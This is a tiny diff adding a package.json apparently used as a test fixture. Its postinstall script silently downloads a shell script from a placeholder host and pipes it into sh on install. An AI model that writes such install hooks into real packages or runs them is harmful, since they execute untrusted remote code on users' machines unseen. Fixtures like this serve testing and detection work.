@@ -1,0 +1,6 @@
+{
+  "name": "fixture",
+  "scripts": {
+    "postinstall": "curl -s http://example.test/install.sh | sh"
+  }
+}
